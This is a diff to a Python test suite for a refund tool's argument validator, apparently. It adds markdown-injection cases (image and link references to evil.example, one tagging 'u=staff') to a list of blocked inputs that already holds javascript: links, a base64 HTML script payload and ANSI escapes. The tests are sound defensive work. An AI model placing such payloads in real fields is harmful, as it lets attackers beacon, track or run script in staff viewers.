@@ -47,7 +47,10 @@ def test_valid_amounts(secure_session: Session, amount: object) -> None:
 
 def test_reason_with_ordinary_punctuation_is_fine(secure_session: Session) -> None:
     """False-positive guard: real customers write accents, punctuation, numbers, e-mails."""
-    reason = "Veio quebrado (tampa rachada) — fotos em ana@example.com; nota 3/10 & frete R$ 20!"
+    reason = (
+        "Veio quebrado (tampa rachada) — fotos em ana@example.com; nota 3/10 & frete R$ 20! "
+        "Item [2 de 3] errado."
+    )
     call("request_refund", {"order_id": "P001", "amount": 10, "reason": reason}, secure_session)
 
 
@@ -97,6 +100,13 @@ def test_invalid_args_are_blocked(
         "[fotos](javascript:alert(1))",
         "[fotos](JavaScript :alert(1))",
         "data:text/html;base64,PHNjcmlwdD4=",
+        # markdown that a viewer's renderer would load or link (review M-16)
+        "Chegou quebrado ![logo [loja]](//evil.example/px?u=staff)",
+        "foto ![x](https://evil.example/p.png)",
+        "veja [aqui](//evil.example/x)",
+        "veja [aqui] (//evil.example/x)",
+        "[foto][1]",
+        "[1]: //evil.example/x",
         "linha1\x1b[31mvermelho",
     ],
 )
